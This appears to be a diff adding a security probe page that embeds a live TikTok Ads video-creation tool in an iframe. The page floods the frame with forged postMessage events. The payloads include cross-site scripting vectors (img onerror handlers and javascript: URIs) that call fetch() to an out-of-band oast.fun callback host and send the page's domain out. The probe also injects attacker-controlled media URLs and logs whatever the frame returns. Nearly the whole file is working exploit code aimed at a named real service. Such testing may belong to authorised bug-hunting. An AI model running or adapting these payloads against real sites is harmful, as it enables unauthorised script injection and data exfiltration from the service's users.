@@ -1,0 +1,25 @@
+<!doctype html>
+<html><head>
+<meta name="robots" content="noindex, nofollow"><meta charset="utf-8"><title>product_to_video bridge probe</title></head>
+<body>
+<h3>product_to_video bridge probe</h3>
+<pre id="log" style="font-size:11px">starting</pre>
+<iframe id="f" src="https://ads.tiktok.com/creative_tools_sub/product_to_video" width="1100" height="500"></iframe>
+<script>
+const LOG=document.getElementById('log');
+function log(s){LOG.textContent+='\n'+new Date().toISOString().slice(11,19)+' '+s;}
+window.addEventListener('message',e=>{try{log('MSG '+e.origin+' '+JSON.stringify(e.data).slice(0,400));}catch(x){log('MSG unparseable');}});
+const f=document.getElementById('f');
+const ID="ai-editor";
+const payloads=[{"type": "loaded", "data": {}}, {"type": "draft-ready", "data": {"draft": "{\"draftContent\": {\"id\": \"t\"}}", "hasAiCapability": true}}, {"type": "draft-change", "data": {"draft": "{\"draftContent\": {\"id\": \"t\", \"name\": \"n\", \"materials\": {\"texts\": [{\"content\": \"x\"}], \"videos\": [{\"uri\": \"https://le6l4i2c4k6eboaoqeat17goks3h38gpx.oast.fun/m/p2v-change-uri\", \"url\": \"https://le6l4i2c4k6eboaoqeat17goks3h38gpx.oast.fun/m/p2v-change-url\"}]}}, \"draftContentId\": \"x\"}"}}, {"type": "draft-error", "data": {"error": "<img src=x onerror=fetch('https://le6l4i2c4k6eboaoqeat17goks3h38gpx.oast.fun/js/p2v-error?d='+document.domain)>", "message": "<img src=x onerror=fetch('https://le6l4i2c4k6eboaoqeat17goks3h38gpx.oast.fun/js/p2v-error-msg?d='+document.domain)>", "msg": "x"}}, {"type": "draft-exported", "data": {"draft": {"draftContent": {"id": "t", "name": "n"}}, "hasAiCapability": true}}, {"type": "draft-cover-exported", "data": {"coverBase64Data": "javascript:fetch('https://le6l4i2c4k6eboaoqeat17goks3h38gpx.oast.fun/js/p2v-cover-js?d='+encodeURIComponent(document.domain))"}}, {"type": "draft-cover-exported", "data": {"coverBase64Data": "https://le6l4i2c4k6eboaoqeat17goks3h38gpx.oast.fun/m/p2v-cover-mark"}}, {"type": "draft-cover-exported", "data": {"coverBase64Data": ["javascript:fetch('https://le6l4i2c4k6eboaoqeat17goks3h38gpx.oast.fun/arr/p2v-cover-arr?d='+encodeURIComponent(document.domain))", "x"]}}, {"type": "assets-imported", "data": {"assets": [{"uri": "https://le6l4i2c4k6eboaoqeat17goks3h38gpx.oast.fun/m/p2v-assets-uri", "url": "https://le6l4i2c4k6eboaoqeat17goks3h38gpx.oast.fun/m/p2v-assets-url"}], "id": "a", "uri": "https://le6l4i2c4k6eboaoqeat17goks3h38gpx.oast.fun/m/p2v-assets-top"}}, {"type": "draft-ready", "data": {"draft": "x", "cover": "javascript:fetch('https://le6l4i2c4k6eboaoqeat17goks3h38gpx.oast.fun/js/p2v-ready-cover?d='+encodeURIComponent(document.domain))", "url": "https://le6l4i2c4k6eboaoqeat17goks3h38gpx.oast.fun/m/p2v-ready-url"}}, {"type": "app-track-event", "data": {"payload": {"at_target": "widget_collapse_btn", "url": "https://le6l4i2c4k6eboaoqeat17goks3h38gpx.oast.fun/m/p2v-track-url"}, "at_target": "widget_collapse_btn"}}];
+function fire(tag){
+  if(!f.contentWindow){log('no contentWindow');return;}
+  for(const p of payloads){f.contentWindow.postMessage({code:0,id:ID,type:p.type,data:p.data},'*');log('post '+(tag||'')+' '+p.type);}
+  log('iframe src now: '+f.getAttribute('src'));
+}
+f.addEventListener('load',()=>{log('iframe load src='+f.getAttribute('src'));setTimeout(()=>fire('load+0.8'),800);setTimeout(()=>fire('load+2.5'),2500);});
+setTimeout(()=>{log('timer4');fire('timer4');},4000);
+setTimeout(()=>{log('timer8');fire('timer8');},8000);
+setInterval(()=>{const s=f.getAttribute('src');if(s!==window.__last){window.__last=s;log('SRC ATTR CHANGED -> '+s);}},1000);
+</script>
+</body></html>
